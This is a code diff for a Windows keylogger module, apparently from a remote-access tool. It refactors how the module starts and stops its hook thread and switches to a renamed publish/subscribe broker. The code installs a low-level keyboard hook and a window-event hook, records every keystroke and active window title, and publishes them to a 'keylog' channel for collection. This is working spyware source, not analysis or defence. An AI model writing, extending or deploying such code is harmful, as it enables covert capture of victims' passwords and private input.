@@ -1,6 +1,7 @@
 #include "modules/keylogger.hpp"
 #include "core/session.hpp"
-#include "core/pubsub_broker.hpp"
+#include "core/pubsub.hpp"
+
 #include <thread>
 #include <mutex>
 #include <iostream>
@@ -59,7 +60,7 @@ LRESULT CALLBACK keyboard_proc(int nCode, WPARAM wParam, LPARAM lParam) {
         int key = pKeyboard->vkCode;
         std::string log = log_keystroke(key);
 
-        PubSubBroker::get_instance().publish("keylog", (const uint8_t*)log.c_str(), log.size(), true);
+        PubSub::instance().publish("keylog", (const uint8_t*)log.c_str(), log.size(), true);
     }
     return CallNextHookEx(NULL, nCode, wParam, lParam);
 }
@@ -78,7 +79,7 @@ void CALLBACK winevent_proc(HWINEVENTHOOK hook, DWORD event, HWND hwnd, LONG idO
     
     std::string payload = "\n[ " + res + " ]\n";
     if (res == "Task Switching") return; // Ignore Alt+Tab window
-    PubSubBroker::get_instance().publish("keylog", (const uint8_t*)payload.c_str(), payload.size(), true);
+    PubSub::instance().publish("keylog", (const uint8_t*)payload.c_str(), payload.size(), true);
 }
 void HookThreadLoop() {
     g_keyhook = SetWindowsHookEx(WH_KEYBOARD_LL, keyboard_proc, NULL, 0);
@@ -106,40 +107,34 @@ void HookThreadLoop() {
     g_thread_id = 0;
 }
 
-
 // -------------------------------- PUBLIC METHODS --------------------------------
-KeyLogger::KeyLogger(std::weak_ptr<Session> session) : m_session(session), m_running(true) {}
+
+KeyLogger::KeyLogger() : m_running(true) {}
 KeyLogger::~KeyLogger() {
-    stop("", {});
+    stop(nullptr, "", {});
 }
 
-void KeyLogger::start(const std::string& sub_action, const std::vector<std::string>& args) {
-    {
-        std::lock_guard<std::mutex> lock(g_mtx);
-        if (g_instance_count == 0) {
-            if (g_thread.joinable()) g_thread.join();
-            g_thread = std::thread(HookThreadLoop);
-
-            // Wait for thread to initialize hook
-            std::this_thread::sleep_for(std::chrono::milliseconds(100));
-        }
-        g_instance_count++;
+void KeyLogger::start(std::shared_ptr<Session> session, const std::string& sub_action, const std::vector<std::string>& args) {
+    std::lock_guard<std::mutex> lock(g_mtx);
+    g_instance_count++;
+    if (g_instance_count == 1) {
+        m_running = true;
+        g_thread = std::thread(HookThreadLoop);
     }
-    m_running = true;
-    while(m_running) std::this_thread::sleep_for(std::chrono::milliseconds(100));
 }
-void KeyLogger::stop(const std::string& sub_action, const std::vector<std::string>& args) {
-    if (!m_running) return;
-    m_running = false;
-
+void KeyLogger::stop(std::shared_ptr<Session> session, const std::string& sub_action, const std::vector<std::string>& args) {
     std::lock_guard<std::mutex> lock(g_mtx);
     if (g_instance_count > 0) {
         g_instance_count--;
         if (g_instance_count == 0) {
-            if (g_thread_id != 0) PostThreadMessage(g_thread_id, WM_QUIT, 0, 0);
-            if (g_thread.joinable()) g_thread.join();
-            g_thread_id = 0;
+            m_running = false;
+            if (g_thread_id != 0) {
+                PostThreadMessage(g_thread_id, WM_QUIT, 0, 0);
+            }
+            if (g_thread.joinable()) {
+                g_thread.join();
+            }
         }
     }
 }
-void KeyLogger::run(const std::string& sub_action, const std::vector<std::string>& args) {}
+void KeyLogger::run(std::shared_ptr<Session> session, const std::string& sub_action, const std::vector<std::string>& args) {}
